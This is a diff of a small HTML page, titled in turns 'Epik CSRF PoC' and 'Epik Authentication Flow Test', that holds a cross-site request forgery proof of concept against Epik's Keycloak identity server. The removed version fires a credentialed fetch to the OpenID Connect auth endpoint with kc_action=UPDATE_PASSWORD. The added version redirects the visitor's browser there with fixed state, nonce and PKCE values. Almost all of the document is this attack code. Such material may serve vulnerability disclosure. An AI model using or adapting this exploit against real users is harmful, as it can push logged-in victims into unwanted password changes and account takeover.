@@ -2,45 +2,27 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Epik Authentication Flow Test</title>
+    <title>Epik CSRF PoC</title>
 </head>
 <body>
-    <h2>Epik CSRF PoC</h2>
-    <button id="test">Run Authentication Test</button>
-    <pre id="result">Waiting...</pre>
+    <h2>Epik Authentication Flow Test</h2>
+    <button onclick="runTest()">Run Test</button>
 <script>
-    document.getElementById("test").onclick = async function () {
-        const endpoint =
-            "https://id.epik.com/auth/realms/epik/protocol/openid-connect/auth";
-        const params = new URLSearchParams({
-            client_id: "account-console",
-            redirect_uri:
-                "https://id.epik.com/auth/realms/epik/account/account-security/signing-in",
-            response_mode: "query",
-            response_type: "code",
-            scope: "openid",
-            state: crypto.randomUUID(),
-            nonce: crypto.randomUUID(),
-            kc_action: "UPDATE_PASSWORD",
-            code_challenge: "TEST_CHALLENGE",
-            code_challenge_method: "S256"
-        });
-        const url = endpoint + "?" + params.toString();
-        document.getElementById("result").textContent =
-            "Sending request...";
-        try {
-            await fetch(url, {
-                method: "GET",
-                mode: "no-cors",
-                credentials: "include"
-            });
-            document.getElementById("result").textContent =
-                "Request dispatched. Check DevTools Network and Cookies.";
-        } catch (error) {
-            document.getElementById("result").textContent =
-                "Request failed: " + error.message;
-        }
-    };
+    function runTest() {
+        const url =
+            "https://id.epik.com/auth/realms/epik/protocol/openid-connect/auth" +
+            "?client_id=account-console" +
+            "&redirect_uri=https%3A%2F%2Fid.epik.com%2Fauth%2Frealms%2Fepik%2Faccount%2Faccount-security%2Fsigning-in" +
+            "&state=cde85c35-cea8-4569-9a6a-c6389075717e" +
+            "&response_mode=query" +
+            "&response_type=code" +
+            "&scope=openid" +
+            "&nonce=200c38e9-e9ec-423b-a9db-48dfdd9391e8" +
+            "&kc_action=UPDATE_PASSWORD" +
+            "&code_challenge=AqSwarKlPPx4cUYKcqoHi4r6MTRmQ2LjRqo_jiRncVA" +
+            "&code_challenge_method=S256";
+        window.location.href = url;
+    }
 </script>
 </body>
 </html>
